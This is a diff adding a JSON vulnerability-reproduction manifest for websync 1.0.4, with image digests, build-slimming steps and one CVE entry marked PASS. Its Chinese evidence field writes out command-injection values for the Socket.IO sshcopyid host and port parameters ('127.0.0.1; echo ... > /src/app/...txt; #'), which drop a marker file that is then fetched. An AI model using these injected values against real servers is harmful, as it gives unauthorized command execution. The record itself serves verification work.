@@ -1,0 +1,42 @@
+{
+  "schema": 1,
+  "software": "websync",
+  "version": "1.0.4",
+  "image": {
+    "tag": "websync:1.0.4",
+    "digest": "sha256:b18e4bb31fde08c27de926727e42b2c949a53777afba478c7f9599293a4eb791",
+    "role": "repro",
+    "slimming": {
+      "profile": "repro-rebuild",
+      "before_bytes": 321686365,
+      "after_bytes": 193233121,
+      "methods": [
+        "switch-base-node22-bookworm-slim-to-node22-alpine",
+        "multi-stage-build",
+        "omit-dev-dependencies",
+        "ignore-install-scripts",
+        "drop-npm-cache-in-build-stage",
+        "remove-npm-npx-corepack-from-runtime"
+      ],
+      "verified_digest": "sha256:b18e4bb31fde08c27de926727e42b2c949a53777afba478c7f9599293a4eb791"
+    },
+    "tar_sha256": "d62d2f4baba7a65f63d95c380091aa5f6d3c155ee3723ce216aea192c4817b22",
+    "tar_bytes": 198394368
+  },
+  "cves": [
+    {
+      "id": "CVE-2026-162194",
+      "verdict": "PASS",
+      "evidence": "websync 1.0.4 Socket.IO sshcopyid 事件 host/port 参数注入 shell 命令: host=`127.0.0.1; echo RV-362c5ca3fb6207da902e259d > /src/app/RV-362c5ca3fb6207da902e259d.txt; #` 与 port=`22; echo RV-362c5ca3fb6207da902e259d-port > ...; #` 后 GET /RV-362c5ca3fb6207da902e259d.txt 与 /RV-362c5ca3fb6207da902e259d-port.txt 均返回标记内容(含 nonce)；对照良性 host 时响应不含 nonce",
+      "verified_on": "sha256:b18e4bb31fde08c27de926727e42b2c949a53777afba478c7f9599293a4eb791",
+      "verified_at": "2026-12-31T09:54:34Z",
+      "nonce": "RV-362c5ca3fb6207da902e259d",
+      "poc": "poc/cve-2026-162194.py",
+      "pcap": "evidence/CVE-2026-162194.pcap",
+      "pcap_sha256": "71ab2358cfd1e6cffd492a8f34bdbc72be489e6ff7247232ca0beede3f0b351f",
+      "pcap_packets": 98,
+      "title": "CVE-2026-162194 —— furier websync 1.0.4 Socket.IO sshcopyid 事件参数注入 OS 命令（复现报告）",
+      "report": "REPORT-CVE-2026-162194.md"
+    }
+  ]
+}
